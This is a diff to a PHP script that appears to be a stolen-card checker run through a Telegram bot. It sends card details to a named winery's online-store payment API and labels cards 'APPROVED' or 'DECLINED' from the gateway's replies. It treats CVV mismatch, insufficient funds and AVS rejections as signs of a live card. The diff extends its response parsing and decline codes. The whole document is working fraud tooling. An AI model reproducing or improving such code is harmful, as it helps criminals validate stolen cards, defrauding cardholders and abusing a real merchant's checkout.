@@ -317,8 +317,18 @@ $req2 = $curl::Post('https://bartonfamilywines.orderport.net/wwwapps/api/payment
 'app-session: '.$jwtToken.'',
 'app-type: webstore',
 'sourceRefId: Customer.CustomerAddressDetailsComponent',] , $cookie,$server);
-$mgs = ($curl::ParseString($req2->body, '"text":"', '"'));
-
+$responseBody = isset($req2->body) ? $req2->body : '';
+$responseCode = isset($req2->code) ? $req2->code : 0;
+$mgs = $curl::ParseString($responseBody, '"text":"', '"');
+if (empty($mgs)) {
+    $mgs = $curl::ParseString($responseBody, '"message":"', '"');
+}
+if (empty($mgs)) {
+    $mgs = $curl::ParseString($responseBody, '"error":"', '"');
+}
+if (empty($mgs)) {
+    $mgs = "Unknown response";
+}
 
 $tiempo_final = microtime(true);
 $tiempo = $tiempo_final - $tiempo_inicial;
@@ -336,25 +346,33 @@ edit_message($chatId,$messageidtoedit,$keyboard,urlencode("<b>[<a href='https://
 [<a href='https://t.me/JRUMACHK_BOT/35'>ϟ</a>] Checked by: <a href='tg://user?id=$userId'>$username</a>[<code>$Rank</code>]
 ━━━━━━━━━━━━━━━━</b>"));
 
-
-if(substr_count($req2->body, ' CVV2 VALUE MISMATCH')){
-$status = "APPROVED ✅ ";
-$response = " CVV2 VALUE MISMATCH";
-}elseif(substr_count($req2->body, 'Gateway Rejected: cvv')){
-$status = "APPROVED ✅ ";
-$response = "Gateway Rejected: cvv";
-}elseif(substr_count($req2->body, 'Insufficient Funds')){
-$status = "APPROVED ✅ ";
-$response = "Insufficient Funds";
-}elseif(substr_count($req2->body, 'Gateway Rejected: avs')){
-$status = "APPROVED ✅ ";
-$response = "Gateway Rejected: avs";
-}elseif(substr_count($req2->body, 'Success') || ($req2->code == "200")){
-$status = "APPROVED ✅ ";
-$response = "APPROVED";
-}else{
-$status = "DECLINED #DEAD ❌";
+$status = "DECLINED ❌";
 $response = $mgs;
+
+if(substr_count($responseBody, 'CVV2 VALUE MISMATCH') || substr_count($responseBody, 'CVV2_VALUE_MISMATCH')){
+$status = "APPROVED ✅";
+$response = "CVV2 VALUE MISMATCH";
+}elseif(substr_count($responseBody, 'Gateway Rejected: cvv') || substr_count($responseBody, 'cvv_check')){
+$status = "APPROVED ✅";
+$response = "Gateway Rejected: cvv";
+}elseif(substr_count($responseBody, 'Insufficient Funds') || substr_count($responseBody, 'insufficient_funds')){
+$status = "APPROVED ✅";
+$response = "Insufficient Funds";
+}elseif(substr_count($responseBody, 'Gateway Rejected: avs') || substr_count($responseBody, 'avs_check')){
+$status = "APPROVED ✅";
+$response = "Gateway Rejected: avs";
+}elseif(substr_count($responseBody, 'Success') || substr_count($responseBody, '"success":true') || $responseCode == 200){
+$status = "APPROVED ✅";
+$response = "APPROVED";
+}elseif(substr_count($responseBody, 'card_declined') || substr_count($responseBody, 'do_not_honor')){
+$status = "DECLINED ❌";
+$response = "Card Declined";
+}elseif(substr_count($responseBody, 'expired_card')){
+$status = "DECLINED ❌";
+$response = "Expired Card";
+}elseif(substr_count($responseBody, 'incorrect_number')){
+$status = "DECLINED ❌";
+$response = "Incorrect Number";
 }
 
 
